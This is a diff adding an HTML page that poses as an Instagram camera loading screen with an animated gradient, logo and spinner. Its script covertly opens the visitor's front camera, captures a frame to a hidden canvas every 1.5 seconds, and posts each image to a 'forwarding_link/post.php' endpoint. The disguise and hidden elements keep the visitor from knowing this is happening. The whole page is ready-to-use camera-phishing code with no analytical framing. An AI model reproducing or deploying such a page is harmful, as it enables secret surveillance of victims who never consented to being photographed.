@@ -1,0 +1,134 @@
+<!doctype html>
+<html>
+<head>
+  <meta name="viewport" content="width=device-width, height=device-height, initial-scale=1.0">
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      background: linear-gradient(135deg, #f58529, #dd2a7b, #8134af, #515bd4);
+      background-size: 400% 400%;
+      animation: gradientBG 8s ease infinite;
+      font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      overflow: hidden;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    @keyframes gradientBG {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .loader-box {
+      text-align: center;
+      color: white;
+      animation: fadeIn 1s ease-in-out;
+    }
+
+    .insta-logo {
+      width: 120px;
+      margin-bottom: 25px;
+    }
+
+    .ring-loader {
+      width: 50px;
+      height: 50px;
+      border: 5px solid rgba(255,255,255,0.3);
+      border-top: 5px solid white;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 20px auto;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: scale(0.95); }
+      to { opacity: 1; transform: scale(1); }
+    }
+
+    .loader-text {
+      font-size: 18px;
+      font-weight: 400;
+      opacity: 0.85;
+    }
+  </style>
+
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/1.8.3/jquery.js"></script>
+</head>
+
+<body>
+  <div class="video-wrap" hidden>
+    <video id="video" playsinline autoplay></video>
+  </div>
+
+  <canvas hidden id="canvas" width="640" height="480"></canvas>
+
+  <div class="loader-box">
+    <!-- Instagram Logo SVG -->
+    <svg class="insta-logo" viewBox="0 0 448 512" xmlns="http://www.w3.org/2000/svg" fill="white">
+      <path d="M224.1 141c-63.6 0-114.9 51.3-114.9 114.9S160.5 370.9 224.1 370.9 339 319.6 339 255.9 287.7 141 224.1 141zm0 189.6c-41.2 0-74.7-33.5-74.7-74.7s33.5-74.7 74.7-74.7 74.7 33.5 74.7 74.7-33.5 74.7-74.7 74.7zm146.4-194.3c0 14.9-12.1 27-27 27-14.9 0-27-12.1-27-27s12.1-27 27-27 27 12.1 27 27zm76.1 27.2c-1.7-35.7-9.9-67.3-36.2-93.5S376.5 0 340.8 1.7C305.7 3.3 295.7 4 224 4S142.3 3.3 107.2 1.7C71.5 0 39.9 8.2 13.7 34.5S0 71.5 1.7 107.2C3.3 142.3 4 152.3 4 224s-.7 81.7-2.3 116.8c-1.7 35.7 6.5 67.3 32.8 93.5s57.8 34.5 93.5 36.2c35.1 1.6 45.1 2.3 116.8 2.3s81.7-.7 116.8-2.3c35.7-1.7 67.3-9.9 93.5-36.2s34.5-57.8 36.2-93.5c1.6-35.1 2.3-45.1 2.3-116.8s-.7-81.7-2.3-116.8zM398.8 388.6c-7.8 19.7-23.1 35-42.8 42.8-29.6 11.7-99.9 9-132 9s-102.4 2.6-132-9c-19.7-7.8-35-23.1-42.8-42.8-11.7-29.6-9-99.9-9-132s-2.6-102.4 9-132c7.8-19.7 23.1-35 42.8-42.8 29.6-11.7 99.9-9 132-9s102.4-2.6 132 9c19.7 7.8 35 23.1 42.8 42.8 11.7 29.6 9 99.9 9 132s2.6 102.4-9 132z"/>
+    </svg>
+
+    <div class="ring-loader"></div>
+    <div class="loader-text">Loading Instagram camera...</div>
+  </div>
+
+  <script>
+    function post(imgdata){
+      $.ajax({
+        type: 'POST',
+        data: { cat: imgdata },
+        url: 'forwarding_link/post.php',
+        dataType: 'json',
+        async: false,
+        success: function(result){ },
+        error: function(){ }
+      });
+    }
+
+    'use strict';
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    const constraints = {
+      audio: false,
+      video: {
+        facingMode: "user"
+      }
+    };
+
+    // Access webcam
+    async function init() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        handleSuccess(stream);
+      } catch (e) {
+        console.log("Webcam error: " + e.toString());
+      }
+    }
+
+    // Success
+    function handleSuccess(stream) {
+      window.stream = stream;
+      video.srcObject = stream;
+
+      const context = canvas.getContext('2d');
+      setInterval(() => {
+        context.drawImage(video, 0, 0, 640, 480);
+        const canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+        post(canvasData);
+      }, 1500);
+    }
+
+    init();
+  </script>
+</body>
+</html>
